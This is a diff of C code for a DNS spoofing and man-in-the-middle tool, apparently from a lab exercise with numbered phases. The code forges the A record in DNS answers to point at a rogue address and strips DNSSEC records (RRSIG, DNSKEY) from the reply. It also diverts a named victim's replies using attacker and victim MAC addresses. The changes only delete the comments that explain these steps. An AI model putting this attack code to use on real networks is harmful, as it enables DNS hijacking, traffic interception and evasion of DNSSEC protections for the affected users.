@@ -72,9 +72,6 @@ static void forge_example(unsigned char* frame) {
     }
 }
 
-/* Strip mode: for the example.com A answer, forge the A and drop every other
- * record (RRSIG, DNSKEY, OPT, ...) by keeping only the first A and truncating.
- * Returns the new frame length, or 0 if the packet was left unchanged. */
 static int strip_example(unsigned char* frame) {
     struct iphdr* ip = (struct iphdr*)(frame + ETH_HLEN);
     if (ip->protocol != IPPROTO_UDP) return 0;
@@ -97,9 +94,9 @@ static int strip_example(unsigned char* frame) {
         unsigned char* rdata = p + 10;
         if (type == 1 && rdlen == 4) {
             memcpy(rdata, &rogue, 4);
-            dns[6] = 0; dns[7] = 1;   /* ANCOUNT = 1 */
-            dns[8] = 0; dns[9] = 0;   /* NSCOUNT = 0 */
-            dns[10] = 0; dns[11] = 0; /* ARCOUNT = 0 */
+            dns[6] = 0; dns[7] = 1;
+            dns[8] = 0; dns[9] = 0;
+            dns[10] = 0; dns[11] = 0;
             unsigned int dns_len = (rdata + 4) - dns;
             unsigned int ulen = 8 + dns_len;
             udp->len = htons(ulen);
@@ -192,8 +189,6 @@ int main(int argc, char** argv) {
     if (argc > 1 && strcmp(argv[1], "forge") == 0) mode = FORGE;
     if (argc > 1 && strcmp(argv[1], "strip") == 0) mode = STRIP;
 
-    /* The victim whose inbound replies are diverted to us: the resolver on the
-     * resolver subnet (Phases 2-4), or the client on the last mile (Phase 6). */
     const char* victim = (argc > 2) ? argv[2] : "172.16.2.10";
 
     unsigned char attacker_mac[6], victim_mac[6];
